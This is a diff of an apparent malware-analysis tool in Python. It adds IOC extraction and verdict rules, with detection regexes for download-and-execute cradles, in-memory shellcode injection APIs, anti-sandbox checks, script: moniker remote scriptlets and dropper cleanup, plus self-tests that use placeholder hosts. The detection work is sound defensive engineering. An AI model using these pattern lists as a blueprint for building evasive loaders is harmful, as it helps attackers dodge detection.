+    res = vbs_emulate(pad + 'WScript.Echo "hello"')
+    assert res["output"] == ["hello"] and time.monotonic() - t0 < 5, res
 
 
 # ----- part: 52_carve.py -------------------------------------------------
@@ -18085,6 +19330,8 @@ def _st_sbx_unavailable() -> None:
 #
 # Extracted URLs/domains/IPs are IOCs only: they are NEVER fetched or resolved.
 
+import itertools
+
 #: TLDs accepted for bare domains (ccTLDs + common/abused gTLDs).  TLDs that clash
 #: with code members or file extensions (".name", ".run", ".py", ".sh", ".ps",
 #: ".zip", ".mov", ...) are only accepted when the domain is the host of a URL.
@@ -18263,11 +19510,42 @@ def _ioc_clean_url(u: str) -> str:
         u = u[:-1]
     u = re.sub(r"(?i)^h(?:xx|tt)p", "http", u)
     u = re.sub(r"(?i)^fxp", "ftp", u)
+    m = re.match(r"(?i)^([a-z][a-z0-9+.\-]*)://", u)
+    if m:                                    # scheme is case-insensitive: hTtPs:// == https://
+        u = m.group(1).lower() + u[m.end(1):]
     for cut in ("'+'", '"+"', "'&'", '"&"', "&quot;", "%27", "'", '"'):
         idx = u.find(cut)
         if idx > 8:
             u = u[:idx]
     return u
+
+
+#: XML / schema namespace hosts: identifiers inside markup (XAML, OOXML, SVG), never contacted
+_IOC_NAMESPACE_HOSTS = {"schemas.microsoft.com", "schemas.openxmlformats.org", "www.w3.org", "w3.org",
+                        "purl.org", "ns.adobe.com", "schemas.xmlsoap.org", "schemas.android.com"}
+
+
+def _ioc_namespace_url(url: str, host: str) -> bool:
+    """True for XML namespace / schema identifiers such as the XAML presentation namespace."""
+    if host not in _IOC_NAMESPACE_HOSTS:
+        return False
+    return "?" not in url and not re.search(r"(?i)\.(?:exe|dll|ps1|vbs|js|hta|zip|msi|bat|cmd|txt|bin)$", url)
+
+
+_IOC_CONCAT_RX = re.compile(r"(\"[^\"\r\n]{0,400}\"|'[^'\r\n]{0,400}')(?:\s*[+&]\s*(\"[^\"\r\n]{0,400}\"|'[^'\r\n]{0,400}'))+")
+
+
+def ioc_join_concat(text: str) -> str:
+    """Join adjacent string-literal concatenations (``"htt" + "ps://a" & "b.test"``) so URLs that
+    a decoder left as concatenation fragments become plain text.  Returns ``text`` unchanged
+    when nothing is joined."""
+    if "+" not in text and "&" not in text:
+        return text
+
+    def join(m: re.Match) -> str:
+        parts = re.findall(r"\"([^\"\r\n]*)\"|'([^'\r\n]*)'", m.group(0))
+        return '"' + "".join(a or b for a, b in parts) + '"'
+    return _IOC_CONCAT_RX.sub(join, text[: LIMITS["max_regex_input"]])
 
 
 def _ioc_host_of(url: str) -> str:
@@ -18330,8 +19608,12 @@ def _ioc_scan(text: str) -> Iterator[tuple[str, str, str]]:
         host = _ioc_host_of(u)
         if not host or len(u) < 10:
             continue
+        # a host without a dot is a string-building leftover ("https://" + "off..."), not an
+        # indicator - except localhost / IP literals
         if not (_ioc_valid_ipv4(host) or ":" in host or _ioc_valid_domain(host, from_url=True)
-                or re.fullmatch(r"[a-z0-9\-]{1,63}", host)):
+                or host == "localhost"):
+            continue
+        if _ioc_namespace_url(u, host):
             continue
         url_spans.append((m.start(), m.start() + len(u)))
         c = _ioc_ctx(t, m.start(), m.end())
@@ -18458,7 +19740,13 @@ def extract_iocs_text(text: str, source: str = "") -> list[dict]:
     Accepts defanged input (``hxxp``, ``[.]``); values are returned refanged.
     """
     out: dict[tuple[str, str], dict] = {}
-    for typ, val, c in _ioc_scan(text or ""):
+    text = text or ""
+    joined = ioc_join_concat(text)
+    scans: Iterable[tuple[str, str, str]] = _ioc_scan(text)
+    if joined != text:
+        scans = itertools.chain(scans, ((t, v, c) for t, v, c in _ioc_scan(joined)
+                                        if t in ("url", "domain", "ip", "c2_channel", "email")))
+    for typ, val, c in scans:
         val = val.strip().strip("'\"`<>()[]{},;")
         if not val:
             continue
@@ -18557,21 +19845,72 @@ def verified_iocs(ctx_or_report: Any) -> list[dict]:
     return [i for i in items if ioc_is_verified(ctx_or_report, i.get("type", ""), i.get("value", ""))]
 
 
+_IOC_RUNS = re.compile(r"([^\w\r\n])\1{255,}")
+#: certificate-authority / CRL / OCSP / timestamp / public DNS-over-HTTPS infrastructure that
+#: every signed PE or TLS library carries as strings
+_IOC_INFRA_SUFFIXES = ("entrust.net", "sectigo.com", "digicert.com", "globalsign.com", "globalsign.net",
+                       "verisign.com", "symcb.com", "symcd.com", "thawte.com", "geotrust.com", "usertrust.com",
+                       "comodoca.com", "comodo.com", "letsencrypt.org", "lencr.org", "icpbrasil.gov.br",
+                       "quad9.net", "cloudflare-dns.com", "opendns.com", "dns.google", "postsignum.cz",
+                       "postsignum.eu", "certigna.fr", "dhimyotis.com", "securetrust.com", "xrampsecurity.com",
+                       "swisssign.com", "swisssign.net", "certicamara.com", "catcert.net", "accv.es", "fnmt.es",
+                       "d-trust.net", "quovadisglobal.com", "oati.net", "oaticerts.com", "firmaprofesional.com",
+                       "camerfirma.com", "ancert.com", "acabogacia.org", "echoworx.com", "ncdc.gov.sa",
+                       "defence.gov.au", "appliedprivacy.net", "godaddy.com", "starfieldtech.com",
+                       "amazontrust.com", "pki.goog", "identrust.com", "buypass.com", "trustwave.com",
+                       "certum.pl", "ssl.com", "actalis.it", "harica.gr", "e-szigno.hu", "microsoft.com",
+                       "windowsupdate.com", "openssl.org", "apache.org")
+_IOC_INFRA_IPS = {"1.1.1.1", "1.0.0.1", "8.8.8.8", "8.8.4.4", "9.9.9.9", "149.112.112.112",
+                  "208.67.222.222", "208.67.220.220", "2001:4860:4860::8888", "2001:4860:4860::8844",
+                  "2606:4700:4700::1111", "2606:4700:4700::1001", "2620:fe::fe", "2620:fe::9",
+                  "2620:119:35::35", "2620:119:53::53"}
+
+
+def _ioc_infra_noise(typ: str, value: str) -> bool:
+    """True for CA / CRL / OCSP / DoH infrastructure strings inside binaries."""
+    v = value.lower()
+    if typ == "ip":
+        return v in _IOC_INFRA_IPS
+    if typ not in ("url", "domain"):
+        return False
+    host = _ioc_host_of(v) if typ == "url" else v
+    if re.match(r"(?:crl\d?|ocsp|crt|cacerts?|aia|pki|timestamp)\.", host):
+        return True
+    return any(host == d or host.endswith("." + d) for d in _IOC_INFRA_SUFFIXES)
+
+
+def _ioc_compact(text: str) -> str:
+    """Large padded layers: collapse long runs of one punctuation char and drop duplicate /
+    punctuation-only lines before scanning (IOCs appear once anyway)."""
+    t = _IOC_RUNS.sub(lambda m: m.group(1) * 8, text[: 4 * LIMITS["max_regex_input"]])
+    seen: dict[str, None] = {}
+    for line in t.splitlines():
+        s = line.strip()
+        if s and not re.fullmatch(r"[\W_]{0,400}", s) and s not in seen:
+            seen[s] = None
+    return "\n".join(seen)
+
+
 @ioc_extractor("text-iocs", priority=50)
 def _ioc_layer_extractor(ctx: AnalysisContext, layer: Layer) -> None:
     """Extract IOCs from every textual layer (and strings of binary layers), with provenance."""
     if layer.kind in _IOC_SKIP_KINDS:
         return
-    if layer.kind in _IOC_STRINGS_KINDS:
+    binary = layer.kind in _IOC_STRINGS_KINDS
+    if binary:
         text = _ioc_strings(layer.data)
         allowed = {"url", "domain", "ip", "email", "registry", "mutex", "user_agent", "wallet",
                    "c2_channel", "path", "task"}
     else:
         text = layer.text
         allowed = set(IOC_TYPES)
+    if len(text) > (1 << 20):
+        text = _ioc_compact(text)
     verified = layer_verified_local(ctx, layer)
     source = layer.label() + ("" if verified else " (AI-proposed, unverified)")
     for ioc in extract_iocs_text(text, source):
+        if binary and _ioc_infra_noise(ioc["type"], ioc["value"]):
+            continue                       # PKI / CRL / OCSP / public-DNS strings of a PE
         if ioc["type"] in allowed:
             added = ctx.add_ioc(ioc["type"], ioc["value"], source, ioc.get("context", ""))
             if added is not None:
@@ -18667,6 +20006,38 @@ def _st_ioc_provenance() -> None:
         ctx.cleanup()
 
 
+@selftest("ioc: concatenated URLs, IPv4 URLs, dotless hosts, XML namespaces, scheme case", "ioc")
+def _st_ioc_concat() -> None:
+    def vals(text: str, typ: str) -> set[str]:
+        return {i["value"] for i in extract_iocs_text(text) if i["type"] == typ}
+    assert "https://cdn.example.test/a.ps1" in vals('u = "htt" + "ps://cdn.exa" & "mple.test/a.ps1"', "url")
+    assert "http://198.51.100.7/x/y.bin" in vals("$u='http://198.51.100.7/x/y.bin'", "url")
+    assert "198.51.100.7" in vals("$u='http://198.51.100.7/x/y.bin'", "ip")
+    assert not vals('$u = "https://" + $h; $v = "https://off"', "url"), vals('$v = "https://off"', "url")
+    assert vals("http://localhost/x", "url")
+    x = '<Window xmlns="http://schemas.microsoft.com/winfx/2006/xaml/presentation"><TextBlock/></Window>'
+    assert not vals(x, "url") and not vals(x, "domain"), (vals(x, "url"), vals(x, "domain"))
+    assert vals('GetObject("script:hTtPs://cdn.example.test/g1")', "url") == {"https://cdn.example.test/g1"}
+
+
+@selftest("ioc: PKI/DoH strings of binaries suppressed, padded text compacted", "ioc")
+def _st_ioc_infra() -> None:
+    assert _ioc_infra_noise("url", "http://crl.sectigo.com/x.crl") and _ioc_infra_noise("ip", "8.8.8.8")
+    assert _ioc_infra_noise("domain", "ocsp.example.test") and not _ioc_infra_noise("domain", "cdn.example.test")
+    pad = ":" * 3_000_000 + "\nu = \"https://cdn.example.test/a\"\n" + ("x = 1\n" * 200_000)
+    c = _ioc_compact(pad)
+    assert len(c) < 1000 and "https://cdn.example.test/a" in c, len(c)
+    ctx = AnalysisContext(b"x", "p.bin")
+    try:
+        lyr = ctx.add_layer(b"MZ\x00\x00http://crl.sectigo.com/r.crl\x00\x00http://cdn.example.test/p.bin\x00")
+        lyr.kind = "pe"
+        _ioc_layer_extractor(ctx, lyr)
+        vals = {i.value for i in ctx.iocs.values()}
+        assert "http://cdn.example.test/p.bin" in vals and not any("sectigo" in v for v in vals), vals
+    finally:
+        ctx.cleanup()
+
+
 # ----- part: 65_verdict.py -----------------------------------------------
 # =============================================================================
 # VERDICT  (behaviour finding rules, scoring, family guess, ATT&CK, justification)
@@ -18713,6 +20084,9 @@ _VD_BEHAVIOURS: list[tuple[str, str, str, int, tuple, str, re.Pattern, str]] = [
                 _VD_FLAGS), "downloads a next stage"),
     ("dynamic_exec", "Dynamic code execution", "medium", 15, ("T1059",), "behaviour",
      re.compile(r"\bInvoke-Expression\b|(?:^|[;|(&\s.'\"{])iex\b|\[ScriptBlock\]::Create|"
+                r"CreateDelegate\(\s*\[Func\[\s*string\s*,\s*scriptblock\s*\]\]|\[type\]\s*['\"]ScriptBlock['\"]|"
+                r"GetMethod\(\s*['\"]Create['\"]|InvokeCommand\.(?:NewScriptBlock|InvokeScript)\b|"
+                r"\.InvokeReturnAsIs\s*\(|"
                 r"\bExecuteGlobal\b|^[ \t]*Execute\b|\bEval\s*\(|\beval\s*\(|\bnew\s+Function\s*\(", _VD_FLAGS),
      "executes code dynamically with Invoke-Expression/eval"),
     ("hidden_window", "Hidden window execution", "medium", 15, ("T1564.003",), "evasion",
@@ -18765,7 +20139,82 @@ _VD_BEHAVIOURS: list[tuple[str, str, str, int, tuple, str, re.Pattern, str]] = [
      "deletes shadow copies"),
     ("log_clear", "Clears event logs", "medium", 20, ("T1070.001",), "evasion",
      re.compile(r"wevtutil(?:\.exe)?\s+cl\b|Clear-EventLog", _VD_FLAGS), "clears event logs"),
+    ("script_moniker", 'script: moniker remote scriptlet (GetObject("script:URL"))', "high", 35,
+     ("T1218", "T1105", "T1559.001"), "network",
+     re.compile(r"GetObject\s*\(\s*[\"']script:|\bscript:\s*(?:https?|hxxps?|ftp)://", _VD_FLAGS),
+     "runs a remote scriptlet through the script: moniker"),
 ]
+
+
+#: behaviours that need two co-occurring traits in one layer: (key, title, severity, score,
+#: attack, category, regex A, regex B, phrase)
+_VD_PAIRS: list[tuple[str, str, str, int, tuple, str, re.Pattern, re.Pattern, str]] = [
+    ("addtype_pinvoke", "Compiles P/Invoke code (Add-Type DllImport)", "high", 30, ("T1106", "T1027.004"),
+     "behaviour", re.compile(r"\bAdd-Type\b", re.I),
+     re.compile(r"DllImport\s*\(\s*[\"']?(?:kernel32|ntdll|user32|advapi32|psapi|amsi)", re.I),
+     "compiles native API declarations at run time (Add-Type DllImport)"),
+    ("hidden_console", "Hides its own console window", "medium", 15, ("T1564.003",), "evasion",
+     re.compile(r"\bGetConsoleWindow\b", re.I), re.compile(r"\bShowWindow(?:Async)?\b", re.I),
+     "hides its console window"),
+    ("fake_gui", "Fake GUI lure window", "medium", 20, ("T1036", "T1204.002"), "delivery",
+     re.compile(r"XamlReader\]?::(?:Load|Parse)|XamlReader\.(?:Load|Parse)|winfx/2006/xaml/presentation", re.I),
+     re.compile(r"<\s*(?:Window|ProgressBar|PasswordBox)\b", re.I),
+     "shows a fake GUI window (XAML) as a lure"),
+]
+
+#: In-memory shellcode execution building blocks (allocate -> copy -> run)
+_VD_SC_ALLOC = re.compile(r"\b(?:VirtualAlloc(?:Ex)?|NtAllocateVirtualMemory|ZwAllocateVirtualMemory)\b", re.I)
+_VD_SC_COPY = re.compile(r"Marshal\]?::Copy\b|\bMarshal\.Copy\b|\b(?:RtlMoveMemory|RtlCopyMemory|WriteProcessMemory|"
+                         r"NtWriteVirtualMemory)\b", re.I)
+_VD_SC_RUN = re.compile(r"\b(?:CreateThread|CreateRemoteThread(?:Ex)?|NtCreateThreadEx|QueueUserAPC|EnumWindows|"
+                        r"EnumChildWindows|EnumSystemLocales\w*|EnumDesktops\w*|CallWindowProc\w*|"
+                        r"CertEnumSystemStore|GetDelegateForFunctionPointer|EnumDateFormats\w*)\b", re.I)
+_VD_SC_RWX = re.compile(r"\bVirtualProtect(?:Ex)?\b[^\r\n]{0,200}?(?:0x40\b|\b64\b|PAGE_EXECUTE_READWRITE)|"
+                        r"\bVirtualAlloc(?:Ex)?\b[^\r\n]{0,200}?(?:0x40\b|PAGE_EXECUTE_READWRITE)", re.I)
+_VD_XOR_LOOP = re.compile(r"-bxor\b|\bXor\b[^\r\n]{0,40}\(|charCodeAt\([^)]*\)\s*\^|\^=\s*\w", re.I)
+#: anti-sandbox / anti-emulation checks (VBS/JS/PowerShell)
+_VD_ANTISANDBOX = (
+    ("sleep timing check", re.compile(r"(?:\bTimer\s*(?:\(\s*\))?\s*-|"
+                                      r"-\s*\w{0,40}\s*\bTimer\b|getTime\(\)\s*-|new\s+Date\(\)\s*-|"
+                                      r"DateDiff\s*\(\s*\"s\")", re.I)),
+    ("running-process count", re.compile(r"Win32_Process\b[\s\S]{0,400}?\.Count\b|"
+                                         r"\.Count\b[\s\S]{0,400}?Win32_Process\b|"
+                                         r"\(Get-Process\)\.Count", re.I)),
+    ("computer/user name length", re.compile(r"\bLen\s*\([^)\r\n]{0,80}(?:COMPUTERNAME|USERNAME|UserName|"
+                                             r"ComputerName)|(?:COMPUTERNAME|USERNAME)%?[^\r\n]{0,40}\.length\b|"
+                                             r"\$env:(?:COMPUTERNAME|USERNAME)\.Length", re.I)),
+    ("hardware profile query", re.compile(r"Win32_ComputerSystem\b[\s\S]{0,400}?(?:TotalPhysicalMemory|Model|"
+                                          r"Manufacturer|NumberOfLogicalProcessors)|Win32_(?:BIOS|DiskDrive|"
+                                          r"VideoController|CacheMemory)\b[\s\S]{0,300}?(?:VMware|VirtualBox|VBOX|"
+                                          r"QEMU|Xen|Hyper-V|Virtual|SerialNumber|Size)", re.I)),
+)
+_VD_KILL_PROC = re.compile(r"Win32_Process\b[\s\S]{0,800}?\.Terminate\b|Stop-Process\b|taskkill(?:\.exe)?\s+/", re.I)
+_VD_DELETE = re.compile(r"\.DeleteFile\b|\bRemove-Item\b|\bdel\s+/[fqs]|\.Delete\s*\(|\bKill\s+\"", re.I)
+_VD_STAGING_DIR = re.compile(r"(?:[A-Z]:\\Users\\Public|%Public%|\$env:Public|%TEMP%|%TMP%|\$env:TEMP|"
+                             r"\\AppData\\Local\\Temp|\\Windows\\Temp|\\ProgramData)\\", re.I)
+_VD_PUBLIC_DROP = re.compile(r"(?:[A-Z]:\\Users\\Public|%Public%|\$env:Public)\\(?:[^\\\r\n\"'<>|]{1,60}\\)?"
+                             r"([A-Za-z0-9_\-]{6,64})\.(exe|dll|scr|vbs|vbe|js|jse|wsf|hta|ps1|bat|cmd|msi|lnk)\b", re.I)
+_VD_PY_EMBED = re.compile(r"python\.org/ftp/python/[\d.]+/python-[\d.]+-embed-[\w]+\.zip", re.I)
+_VD_PY_RUN = re.compile(r"\bpythonw?(?:\.exe)?\b[^\r\n]{0,200}?\.py\b|\.py\b[^\r\n]{0,200}?\bpythonw?(?:\.exe)?\b", re.I)
+_VD_RMM = re.compile(r"\b(QuickSupport|quick-support|TeamViewer(?:_?QS)?|AnyDesk|ScreenConnect|ConnectWise\s*Control|"
+                     r"RustDesk|Atera(?:Agent)?|Splashtop|SimpleHelp|NetSupport|LogMeIn|RemotePC|"
+                     r"MeshAgent|Zoho\s*Assist|SupRemo)\b", re.I)
+_VD_EXEC_SINKS = {"dynamic_exec", "reflective_load", "shellcode_injection", "process_spawn"}
+_VD_LOLBIN_EXEC = ("msiexec", "regsvr32", "rundll32", "mshta", "cmstp", "installutil", "regasm", "regsvcs",
+                   "msbuild", "odbcconf", "msxsl", "ieexec")
+
+
+def _vd_random_name(name: str) -> bool:
+    """Random-looking file base name (mixed case + digits, no vowel runs typical of words)."""
+    if len(name) < 8:
+        return False
+    digits = sum(c.isdigit() for c in name)
+    upper = sum(c.isupper() for c in name)
+    lower = sum(c.islower() for c in name)
+    vowels = sum(c in "aeiouAEIOU" for c in name)
+    letters = upper + lower
+    return bool(letters) and ((digits >= 2 and upper >= 2 and lower >= 2) or
+                              (letters >= 10 and vowels / letters < 0.2))
 
 #: LOLBin -> (human proxy name, ATT&CK)
 _VD_LOLBIN_ATTACK = {
@@ -18807,32 +20256,68 @@ def _vd_ioc_ok(ctx: AnalysisContext, ioc: IOC) -> bool:
         return False
 
 
+_VD_RUNS = re.compile(r"([^\w\r\n])\1{255,}")
+
+
+def vd_compact_text(text: str, threshold: int = 1 << 20) -> str:
+    """Large padded scripts: collapse runs of one punctuation/space character and drop
+    duplicate or punctuation-only lines so regex rules see the code once (bounded)."""
+    if len(text) <= threshold:
+        return text
+    t = _VD_RUNS.sub(lambda m: m.group(1) * 8, text[: 4 * LIMITS["max_regex_input"]])
+    seen: dict[str, None] = {}
+    for line in t.splitlines():
+        s = line.strip()
+        if s and not re.fullmatch(r"[\W_]{0,400}", s) and s not in seen:
+            seen[s] = None
+    return "\n".join(seen)[: LIMITS["max_regex_input"]]
+
+
 def _vd_layer_texts(ctx: AnalysisContext) -> Iterator[tuple[Layer, str]]:
     """Script / text layers that behaviour rules should look at (bounded, verified only)."""
+    cache = ctx.__dict__.setdefault("_vd_text_cache", {})
     for lyr in ctx.layers:
         if not _vd_verified(ctx, lyr):
             continue
         if lyr.kind == "script" or (lyr.kind in ("rtf", "eml", "flatopc") and lyr.size < 8 * 1024 * 1024):
-            yield lyr, lyr.text[: LIMITS["max_regex_input"]]
+            if lyr.id not in cache:
+                cache[lyr.id] = vd_compact_text(lyr.text)[: LIMITS["max_regex_input"]]
+            yield lyr, cache[lyr.id]
 
 
 @finding_rule("script-behaviours", priority=40)
 def _vd_rule_behaviours(ctx: AnalysisContext) -> None:
     """Behaviour regexes over every decoded script layer."""
     per_layer: dict[int, set[str]] = collections.defaultdict(set)
+    decrypt_layers: set[int] = set()
     for lyr, text in _vd_layer_texts(ctx):
+        keys = per_layer[lyr.id]
         for key, title, sev, score, attack, cat, rx, phrase in _VD_BEHAVIOURS:
             if rx.search(text):
-                per_layer[lyr.id].add(key)
+                keys.add(key)
                 ctx.add_finding(key, title, sev, score, phrase, attack, lyr.label(), cat)
-        if per_layer[lyr.id] & {"dynamic_exec", "reflective_load"} and _VD_DECRYPT_RX.search(text):
+        for key, title, sev, score, attack, cat, rxa, rxb, phrase in _VD_PAIRS:
+            if rxa.search(text) and rxb.search(text):
+                keys.add(key)
+                ctx.add_finding(key, title, sev, score, phrase, attack, lyr.label(), cat)
+        if lyr.meta.get("dynamic_exec") is True:
+            # a decoder saw the decoded stage being run through ScriptBlock/Invoke
+            keys.add("dynamic_exec")
+            ctx.add_finding("dynamic_exec", "Dynamic code execution", "medium", 15,
+                            "executes code dynamically with Invoke-Expression/eval", ("T1059",),
+                            lyr.label(), "behaviour")
+        _vd_layer_combos(ctx, lyr, text, keys)
+        if _VD_DECRYPT_RX.search(text) or ("download_cradle" in keys and _VD_XOR_LOOP.search(text)):
+            # AES anywhere in the chain; an XOR loop only next to the download (VBS Xor is
+            # mostly string decoding, not payload decryption)
+            decrypt_layers.add(lyr.id)
+        if keys & {"dynamic_exec", "reflective_load"} and _VD_DECRYPT_RX.search(text):
             ctx.add_finding("encrypted_loader", "Decrypts and runs an embedded payload", "high", 30,
                             "Ciphertext is decrypted in memory and the result is executed / loaded",
                             ("T1140", "T1027.013", "T1059"), lyr.label(), "behaviour")
     # download + execute in the same layer or chain
     for lid, keys in per_layer.items():
-        if "download_cradle" in keys and ("dynamic_exec" in keys or "reflective_load" in keys
-                                          or "process_spawn" in keys):
+        if ("download_cradle" in keys and keys & _VD_EXEC_SINKS) or "script_moniker" in keys:
             lyr = ctx.layers[lid]
             ctx.add_finding("download_execute", "Downloads and executes a remote payload", "critical", 45,
                             "Remote content is fetched and executed", ("T1105", "T1059"),
@@ -18842,6 +20327,123 @@ def _vd_rule_behaviours(ctx: AnalysisContext) -> None:
         ctx.add_finding("download_execute", "Downloads and executes a remote payload", "critical", 40,
                         "Remote content is fetched and executed across layers", ("T1105", "T1059"),
                         "decoded layers", "network")
+    # download -> decrypt -> execute in memory (across the decoded chain)
+    all_keys = set().union(*per_layer.values()) if per_layer else set()
+    if "download_cradle" in all_keys and all_keys & {"dynamic_exec", "reflective_load", "shellcode_injection"}:
+        hits = [lid for lid in decrypt_layers
+                if per_layer[lid] & {"download_cradle", "dynamic_exec", "reflective_load", "shellcode_injection"}]
+        if hits:
+            ctx.add_finding("download_decrypt_exec", "Downloads encrypted payload and executes it in memory",
+                            "critical", 50, "A downloaded blob is decrypted (AES / XOR) and run without "
+                            "touching disk", ("T1105", "T1140", "T1620", "T1059"),
+                            ctx.layers[hits[0]].label(), "network")
+
+
+def _vd_layer_combos(ctx: AnalysisContext, lyr: Layer, text: str, keys: set[str]) -> None:
+    """Multi-trait behaviours inside one layer (shellcode runner, anti-sandbox, cleanup, ...)."""
+    src = lyr.label()
+    alloc, rwx = bool(_VD_SC_ALLOC.search(text)), bool(_VD_SC_RWX.search(text))
+    if (alloc or rwx) and _VD_SC_COPY.search(text) and (_VD_SC_RUN.search(text) or (alloc and rwx)):
+        keys.add("shellcode_injection")
+        ctx.add_finding("shellcode_injection", "In-memory shellcode execution", "critical", 50,
+                        "allocates executable memory, copies code into it and runs it (VirtualAlloc / "
+                        "copy / thread or callback)", ("T1055", "T1620", "T1106"), src, "behaviour")
+    why = [label for label, rx in _VD_ANTISANDBOX if rx.search(text)
+           and (label != "sleep timing check" or re.search(r"\bSleep\b|Start-Sleep", text, re.I))]
+    if why:
+        keys.add("anti_sandbox")
+        ctx.add_finding("anti_sandbox", "Anti-sandbox checks", "medium", 20, ", ".join(why[:4]),
+                        ("T1497", "T1497.001", "T1082"), src, "evasion")
+    if _VD_KILL_PROC.search(text) and _VD_DELETE.search(text) and _VD_STAGING_DIR.search(text):
+        keys.add("artifact_cleanup")
+        ctx.add_finding("artifact_cleanup", "Cleanup of dropped malware artifacts", "medium", 25,
+                        "kills a process and deletes files it dropped in a staging folder",
+                        ("T1070.004", "T1489"), src, "evasion")
+    drops = [m for m in _VD_PUBLIC_DROP.finditer(text) if _vd_random_name(m.group(1))]
+    if drops:
+        keys.add("public_staging")
+        ctx.add_finding("public_staging", "Random-named executable/script in C:\\Users\\Public", "medium", 15,
+                        f"{len({m.group(0).lower() for m in drops})} random-looking file name(s) staged in "
+                        "the Public profile", ("T1074.001", "T1036"), src, "behaviour")
+    if _VD_PY_EMBED.search(text) and (_VD_PY_RUN.search(text) or re.search(r"\.py\b", text)):
+        keys.add("python_runtime")
+        ctx.add_finding("python_runtime", "Downloads portable Python runtime to run a script payload", "high", 35,
+                        "fetches the embeddable Python distribution and runs a Python script with it",
+                        ("T1105", "T1059.006"), src, "network")
+    exe_ = re.search(r"\bExecute(?:Global)?\b", text, re.I)
+    if exe_ and re.search(r"ADODB\.Stream|SaveToFile", text, re.I) and re.search(
+            r"ShellExecute|\.Run\b|\bShell\s*\(|\.Exec\b", text, re.I):
+        keys.add("dropper_skeleton")
+        ctx.add_finding("dropper_skeleton", "Dropper skeleton (decode, write, execute)", "high", 30,
+                        "dynamic Execute plus ADODB.Stream file write and a process launch",
+                        ("T1059.005", "T1105", "T1027"), src, "behaviour")
+    rmm = _VD_RMM.search(text)
+    if rmm and ("download_cradle" in keys or re.search(r"\.(?:exe|msi)\b", text, re.I)):
+        keys.add("rmm_installer")
+        ctx.add_finding("rmm_installer", "Remote access tool installer", "medium", 15,
+                        f"fetches / installs a remote-support tool ({rmm.group(1)}); possible PUA/RMM",
+                        ("T1219",), src, "behaviour")
+
+
+def _vd_padded(data: bytes) -> bool:
+    """True for a large binary whose tail (or bulk) is one repeating byte (binary padding)."""
+    n = len(data)
+    if n < 4 * 1024 * 1024:
+        return False
+    tail = data[-65536:]
+    if len(set(tail)) == 1:
+        b = tail[:1]
+        run = n - len(data.rstrip(b))
+        return run >= n // 3 or run >= 8 * 1024 * 1024
+    sample = data[n // 4: n // 4 + 1048576]
+    return bool(sample) and collections.Counter(sample).most_common(1)[0][1] > 0.95 * len(sample)
+
+
+@finding_rule("combined-behaviours", priority=75)
+def _vd_rule_combined(ctx: AnalysisContext) -> None:
+    """Cross-rule combinations: download + LOLBin execution."""
+    keys = set(ctx.findings)
+    if "executable_payload" in keys and keys & {"emu_file_drop", "file_write"} and keys & {
+            "emu_spawn", "emu_spawn_interpreter", "process_spawn"}:
+        ctx.add_finding("script_drop_exec_pe", "Script drops and executes a PE", "critical", 45,
+                        "the script writes an executable to disk and launches it", ("T1105", "T1204.002", "T1059"),
+                        "decoded layers", "behaviour")
+    padded = [lyr for lyr in ctx.layers if lyr.kind in TERMINAL_KINDS and _vd_padded(lyr.data)]
+    if padded:
+        ctx.add_finding("padded_payload", "Oversized padded payload", "medium", 20,
+                        "executable inflated with repeating-byte padding / truncated member to evade "
+                        "size-limited scanning", ("T1027.001",), padded[0].label(), "evasion")
+    if keys & {"download_cradle", "emu_download"}:
+        lol = sorted(k.split("_", 1)[1] for k in keys if k.startswith("lolbin_") and k.split("_", 1)[1]
+                     in _VD_LOLBIN_EXEC)
+        if lol:
+            ctx.add_finding("download_lolbin_exec", "Downloads a payload and executes it via a LOLBin", "critical",
+                            45, "the downloaded file is run with " + ", ".join(lol), ("T1105", "T1218"),
+                            "decoded layers", "network")
+
+
+_VD_DOCLINK_SRC = re.compile(r"(?i)hyperlink|relationship|cell text|sharedStrings|document text|link target|"
+                             r"\bdocument\.xml\b|comment|footnote|header|footer")
+
+
+def _vd_doclink_only(ioc: IOC) -> bool:
+    """True when every source of a network IOC is document hyperlink/text content."""
+    return bool(ioc.sources) and all(_VD_DOCLINK_SRC.search(str(s)) and not re.search(r"(?i)\blayer\b", str(s))
+                                     for s in ioc.sources)
+
+
+@finding_rule("doc-hyperlink-guard", priority=90)
+def _vd_rule_doclink_guard(ctx: AnalysisContext) -> None:
+    """False-positive guard: URLs that only come from document hyperlinks / cell text are not
+    macro network indicators; neutralise findings that counted them as such."""
+    urls = [i for i in ctx.iocs.values() if i.type == "url"]
+    if not urls or not all(_vd_doclink_only(i) for i in urls):
+        return
+    f = ctx.findings.get("autoexec_download")
+    if f is not None:
+        f.severity, f.score = "info", 0
+        f.title = "Auto-exec macro; URLs present only as document hyperlinks"
+        f.description = "the URLs are hyperlinks / cell text, not referenced by macro code"
 
 
 @finding_rule("lolbins", priority=45)
@@ -18862,6 +20464,13 @@ def _vd_rule_lolbins(ctx: AnalysisContext) -> None:
                         ("T1218",), "decoded layers", "evasion")
 
 
+def _vd_unknown_layers(ctx: AnalysisContext) -> list[Layer]:
+    """Undecoded obfuscated layers, minus those whose next stage only exists on the network
+    (emulation reached the download: nothing is left to decode offline)."""
+    return [lyr for lyr in ctx.layers if lyr.status == "unknown_obfuscation"
+            and not lyr.meta.get("remote_stage") and not (lyr.triage or {}).get("crypto_on_runtime_data")]
+
+
 @finding_rule("obfuscation", priority=50)
 def _vd_rule_obfuscation(ctx: AnalysisContext) -> None:
     """Obfuscation / decoding chain and undecodable layers."""
@@ -18875,7 +20484,7 @@ def _vd_rule_obfuscation(ctx: AnalysisContext) -> None:
         ctx.add_finding("obfuscation", f"Obfuscated script ({n} decoded layer{'s' if n != 1 else ''})",
                         sev, min(25, 10 + 5 * n), ", ".join(names[:4]), ("T1027", "T1140"),
                         obf[0].label() if obf else decoded[0].label(), "obfuscation")
-    unk = [lyr for lyr in ctx.layers if lyr.status == "unknown_obfuscation"]
+    unk = _vd_unknown_layers(ctx)
     if unk:
         ctx.add_finding("unknown_obfuscation", "Undecoded obfuscated layer", "low", 10,
                         "re-run with AI assistance", ("T1027",), unk[0].label(), "obfuscation")
@@ -19038,6 +20647,11 @@ def _vd_rule_clickfix(ctx: AnalysisContext) -> None:
                             ("T1204.004", "T1115", "T1059.001"), lyr.label(), "delivery")
 
 
+def _vd_has_decoded_child(ctx: AnalysisContext) -> bool:
+    """True when any layer was decoded / extracted from another one."""
+    return any(lyr.parent is not None for lyr in ctx.layers)
+
+
 def _vd_fingerprint_names(ctx: AnalysisContext) -> list[str]:
     names: list[str] = []
     for lyr in ctx.layers:
@@ -19110,7 +20724,7 @@ def compute_verdict(ctx: AnalysisContext) -> dict:
     """
     findings = list(ctx.findings.values())
     score = _vd_score(findings)
